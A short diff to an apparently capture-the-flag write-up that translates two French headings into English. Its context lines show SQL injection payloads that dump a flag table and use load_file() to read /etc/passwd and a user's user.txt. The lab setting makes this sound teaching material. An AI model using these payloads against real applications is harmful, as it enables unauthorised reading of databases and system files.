@@ -167,7 +167,7 @@ jordan' union select group_concat(one,':') from flag-- -
 
 ## **SQLI - Read Files**
 
-Lecture de `/etc/passwd` :
+Read `/etc/passwd`:
 
 ```sql
 jordan' union select load_file('/etc/passwd');-- -
@@ -179,7 +179,7 @@ We find a `uhc` user.
 
 ### Flag user.txt
 
-Lecture de `user.txt` :
+Read `user.txt`:
 
 ```sql
 jordan' union select load_file('/home/uhc/user.txt');-- -
